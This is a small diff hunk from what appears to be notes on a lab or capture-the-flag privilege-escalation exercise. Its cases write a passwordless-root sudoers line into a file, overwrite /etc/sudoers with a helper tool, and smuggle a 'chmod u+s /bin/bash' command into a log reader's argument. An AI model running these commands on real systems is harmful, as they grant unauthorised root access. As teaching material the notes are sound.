@@ -345,7 +345,7 @@ sudo bash
 - Case2:   
 echo "matryoshka ALL=(ALL) NOPASSWD: ALL" >  images/sudoers.jpg
 sudo ./image_tool -b images/sudoers.jpg /etc/sudoers
-sudo bash
+su
 
 - Case3:
 /usr/local/bin/log_reader "1.log;chmod u+s /bin/bash"
